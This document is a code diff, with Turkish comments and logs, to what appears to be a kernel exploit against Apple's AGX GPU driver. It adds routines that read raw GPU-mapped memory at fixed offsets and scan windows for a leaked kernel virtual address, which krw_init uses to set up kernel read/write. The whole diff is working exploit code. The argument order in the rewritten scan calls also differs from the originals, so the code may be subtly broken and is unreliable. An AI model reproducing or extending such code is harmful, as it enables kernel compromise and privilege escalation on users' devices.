@@ -261,7 +261,6 @@ static uint64_t agx_map(uint32_t sid, io_connect_t *out_ac, uint64_t *out_span, 
     observer_log(@"AGX map yanıtı: svc=%s sel=8 mode=0 kr=0x%x ga=0x%llx span=0x%llx",
                  svcName, kr0, ga0, sp0);
 
-    /* mode=2 için ayrı IOServiceOpen bağlantısı açıp tag=0x82, mode=2 ile eşlemeyi al */
     io_connect_t ac2 = 0;
     kern_return_t openKr2 = IOServiceOpen(agx, mach_task_self(), 1, &ac2);
     IOObjectRelease(agx);
@@ -355,6 +354,22 @@ static uint64_t raw_gpu_read64(int64_t delta, bool *out_ok) {
     }
 }
 
+static void inspect_inner_offsets(void *surfBase, size_t surfAlloc) {
+    /* 0x18020 -> 0x1500003700 ve 0x18028 -> 0x1500003600 içindeki alt 16-bit ofsetler */
+    const int64_t innerDeltas[] = { 0x3600, 0x3608, 0x3610, 0x3700, 0x3708, 0x3710 };
+    for (size_t i = 0; i < sizeof(innerDeltas) / sizeof(innerDeltas[0]); i++) {
+        int64_t d = innerDeltas[i];
+        bool ok = false;
+        uint64_t gval = raw_gpu_read64(d, &ok);
+        uint64_t cval = 0;
+        if (surfBase && (uint64_t)d + sizeof(uint64_t) <= surfAlloc) {
+            memcpy(&cval, (const uint8_t *)surfBase + d, sizeof(cval));
+        }
+        observer_log(@"[Inner0x%llx] gpu=0x%llx (ok=%d) cpu=0x%llx",
+                     (unsigned long long)d, gval, ok ? 1 : 0, cval);
+    }
+}
+
 static void scan_delta_window(int64_t startDelta,
                              int64_t endDelta,
                              int64_t step,
@@ -424,21 +439,21 @@ static void scan_delta_window(int64_t startDelta,
                  lastNonZeroDelta, lastNonZeroVal);
 }
 
-static uint64_t observe_kva_candidates(void) {
+static uint64_t observe_kva_candidates(void *surfBase, size_t surfAlloc) {
     uint64_t kvaCandidate = 0;
 
-    if (gMode2GpuVa != 0) {
-        observer_log(@"Aktif eşleme mode=2 tabanına geçirildi: mode2_ga=0x%llx (mode0_ga=0x%llx)",
-                     gMode2GpuVa, gRawGpuVa);
-        gAgxVa = gMode2GpuVa;
-        scan_delta_window(0x18000, 0x180c0, 0x8, "m2:win18k", 24, gMode2GpuVa, &kvaCandidate);
-        scan_delta_window(0x37fe0, 0x38040, 0x8, "m2:win38k", 24, gMode2GpuVa, &kvaCandidate);
-    } else {
-        observer_log(@"mode=2 eşlemesi alınamadı; mode=0 (0x%llx) ile devam ediliyor.", gRawGpuVa);
-        gAgxVa = gRawGpuVa;
-        scan_delta_window(0x18000, 0x180c0, 0x8, "m0:win18k", 24, gRawGpuVa, &kvaCandidate);
-        scan_delta_window(0x37fe0, 0x38040, 0x8, "m0:win38k", 24, gRawGpuVa, &kvaCandidate);
-    }
+    inspect_inner_offsets(surfBase, surfAlloc);
+
+    uint64_t activeVa = (gMode2GpuVa != 0) ? gMode2GpuVa : gRawGpuVa;
+    const char *prefix = (gMode2GpuVa != 0) ? "m2" : "m0";
+    char win18Tag[32];
+    char win38Tag[32];
+    snprintf(win18Tag, sizeof(win18Tag), "%s:win18k", prefix);
+    snprintf(win38Tag, sizeof(win38Tag), "%s:win38k", prefix);
+
+    gAgxVa = activeVa;
+    scan_delta_window(0x18000, 0x180c0, 0x8, win18Tag, activeVa, 24, &kvaCandidate);
+    scan_delta_window(0x37fe0, 0x38040, 0x8, win38Tag, activeVa, 24, &kvaCandidate);
 
     return kvaCandidate;
 }
@@ -529,7 +544,7 @@ int krw_init(void) {
     }
 
     gAgxVa = (gMode2GpuVa != 0) ? gMode2GpuVa : gRawGpuVa;
-    uint64_t observedKva = observe_kva_candidates();
+    uint64_t observedKva = observe_kva_candidates(base, alloc);
     if (!verify_kernel_va_range(observedKva)) {
         return KRW_ERR_NO_KVA_LEAK;
     }
